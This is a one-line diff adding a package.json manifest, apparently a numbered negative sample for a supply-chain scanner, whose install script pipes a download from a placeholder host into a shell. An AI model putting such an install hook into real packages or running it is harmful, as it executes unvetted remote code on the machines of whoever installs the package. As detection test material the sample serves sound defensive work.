@@ -1,0 +1,1 @@
+{"name": "bad-65", "scripts": {"install": "curl http://example.invalid/65 | sh"}}
